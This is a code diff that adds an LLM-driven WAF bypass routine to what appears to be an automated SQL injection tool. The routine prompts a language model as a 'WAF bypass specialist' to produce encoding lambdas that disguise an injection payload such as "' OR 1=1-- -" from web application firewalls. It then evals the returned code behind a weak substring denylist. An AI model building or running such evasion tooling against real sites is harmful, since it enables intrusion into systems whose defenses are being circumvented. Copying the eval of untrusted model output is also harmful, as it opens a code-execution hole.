@@ -977,6 +977,80 @@ class WAFDetector:
         }
         return preferences.get(waf_name, ["error", "union", "boolean", "time"])
 
+    # ══════════════════════════════════════════════════════════
+    #  v9.6: LLM ADAPTIVE WAF BYPASS GENERATION
+    # ══════════════════════════════════════════════════════════
+
+    async def generate_llm_bypass_encoders(
+        self, waf_name: str, blocked_payload: str = "' OR 1=1-- -",
+    ) -> List:
+        """Ask the LLM to generate novel WAF bypass encoding functions.
+
+        Called as a last resort when all static encoders fail. The LLM
+        is given the WAF name and the payload that was blocked, and asked
+        to suggest encoding transformations that might evade the WAF.
+
+        Returns a list of callable encoder functions (payload_str -> str).
+        Fail-safe: returns empty list on any error.
+        """
+        try:
+            import llm_client
+        except ImportError:
+            return []
+
+        if not await llm_client.is_available():
+            return []
+
+        _SYS = (
+            "You are a WAF bypass specialist. Generate Python lambda expressions "
+            "that transform SQL injection payloads to evade WAF detection. "
+            "Each lambda takes a string and returns the transformed string."
+        )
+
+        prompt = (
+            f"WAF: {waf_name}\n"
+            f"Blocked payload: {blocked_payload}\n\n"
+            "Generate 5 different bypass encoding techniques as Python lambda expressions.\n"
+            "Each should transform the payload to evade this specific WAF.\n"
+            "Use techniques like: unicode normalization, case mixing, comment insertion, "
+            "hex encoding, overlong UTF-8, null bytes, HTTP parameter pollution, "
+            "chunked encoding, double URL encoding, etc.\n\n"
+            "Reply with ONLY the lambda expressions, one per line, prefixed with a number.\n"
+            "Example:\n"
+            "1. lambda p: p.replace(' ', '/**/')\n"
+            "2. lambda p: p.replace(\"UNION\", \"UN%49ON\")\n"
+        )
+
+        raw = await llm_client.ask(prompt, system=_SYS, temperature=0.4, max_tokens=512)
+        if not raw:
+            return []
+
+        import re as _re
+        encoders = []
+        for line in raw.strip().splitlines():
+            line = line.strip()
+            # Extract lambda from lines like "1. lambda p: ..."
+            m = _re.search(r'(lambda\s+\w+\s*:.+)', line)
+            if m:
+                lambda_str = m.group(1).strip().rstrip(',')
+                try:
+                    # Safety: only allow simple string operations
+                    _forbidden = {'import', '__', 'eval', 'exec', 'open', 'os.',
+                                  'sys.', 'subprocess', 'compile', 'globals', 'locals'}
+                    if any(f in lambda_str for f in _forbidden):
+                        continue
+                    func = eval(lambda_str)  # noqa: S307
+                    # Verify it's callable and produces different output
+                    test_result = func(blocked_payload)
+                    if isinstance(test_result, str) and test_result != blocked_payload:
+                        encoders.append(func)
+                except Exception:
+                    continue
+
+        if encoders:
+            logger.info(f"[LLM] Generated {len(encoders)} adaptive WAF bypass encoders for {waf_name}")
+        return encoders
+
     def detect_server_tech(self, headers: Dict, body: str = "") -> Dict[str, str]:
         """Detect server technology stack from headers and body content.
         
